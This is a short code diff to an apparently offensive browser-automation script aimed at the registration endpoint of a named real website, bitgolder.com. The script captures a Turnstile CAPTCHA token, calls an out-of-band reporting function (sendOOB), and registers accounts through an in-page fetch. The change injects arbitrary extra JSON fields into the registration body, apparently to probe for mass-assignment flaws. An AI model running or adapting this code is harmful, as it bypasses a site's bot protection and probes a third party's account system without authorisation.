@@ -133,7 +133,8 @@ async function main() {
   if (token) {
     diag.token = token; diag.token_len = token.length;
     if (!TARGET_URL.includes('bitgolder.com')) { console.log('TOKEN(control) len=' + token.length); await sendOOB(); try { child.kill('SIGKILL'); } catch (e) {} process.exit(0); }
-    const regBody = { name: NAME, email: EMAIL, password: PASSWORD, turnstile: token };
+    const regBody = { name: NAME, email: EMAIL, password: PASSWORD, turnstile: token, ...(process.env.EXTRA_JSON ? JSON.parse(process.env.EXTRA_JSON) : {}) };
+    diag.regBody_keys = Object.keys(regBody); diag.extra_json = process.env.EXTRA_JSON || null;
     try {
       const reg = await evalJS(`(async (b) => { const r = await fetch('/api/auth/register', { method: 'POST', headers: { 'content-type': 'application/json', 'accept': 'application/json' }, body: JSON.stringify(b), credentials: 'include' }); const t = await r.text(); return { status: r.status, body: t.slice(0, 4000), via: 'page-fetch' }; })(${JSON.stringify(regBody)})`);
       diag.status = reg.status; diag.body = reg.body; diag.via = reg.via;
